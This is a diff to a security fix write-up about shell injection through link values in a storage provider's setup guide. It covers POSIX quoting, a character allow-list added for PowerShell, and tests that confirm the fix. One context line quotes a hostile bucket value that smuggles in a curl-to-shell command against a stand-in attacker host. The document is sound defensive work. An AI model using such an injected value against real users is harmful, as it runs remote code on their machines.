@@ -71,14 +71,23 @@ own to what the person copies into a terminal (`x;curl${IFS}evil.example|sh`).
 **Root cause (verified by test).** Only `corsCmd` quoted its values with `shellQuote`; the other
 command lines interpolated `ep` and `bkt` directly.
 
-**Fix.** Every command line quotes the endpoint and bucket with `shellQuote`. The key ID and region
-appear only on `#` comment lines; the key ID can't hold whitespace (url-params.js) and the region
-comes from a parsed hostname, so neither can leave its comment.
+**Fix.** Every command line quotes the endpoint and bucket with `shellQuote`. That quoting is POSIX
+only: pasted into PowerShell (the guide has a Windows step), a value with an apostrophe or a curly
+quote still ran its own command (QA f2 on !33, BUCKET-31's PowerShell probe). So `SetupGuide` also
+prints a bucket only if it uses `A-Z a-z 0-9 . _ -`, and an endpoint only if it uses those and
+`: / ~ %`; any other value shows the guide's placeholder, whatever its source (link, form, saved
+entry). The key ID and region appear only on `#` comment lines (a comment in PowerShell too); the
+key ID can't hold whitespace (url-params.js) and the region comes from a parsed hostname, so
+neither can leave its comment.
 
 **Test.** `test/components/setup-guide.test.jsx` "link values are quoted in every command": for each
 provider's guide, no command line has the hostile bucket or endpoint outside single quotes, and the
-bucket still appears quoted. Before the fix it fails for B2, R2, AWS, Spaces, MinIO and Generic (run
-20261227-165731); with it all seven pass (run 20261227-170358).
+placeholder appears quoted in its place. Before the fix it fails for B2, R2, AWS, Spaces, MinIO and
+Generic (run 20261227-165731); with it all seven pass (run 20261227-170358). "values outside a
+name's characters are not printed": straight and curly apostrophes in the bucket or endpoint never
+reach a command, and ordinary names (capitals, dots, underscores, a port) still do. On b89578c
+(quoting only) 14 of the guide's tests fail (run 20261227-173145); with the character check they
+pass, with all 685 component tests (run 20261227-173240).
 
 **Why it wasn't caught earlier.** The guide's tests used ordinary names only.
 
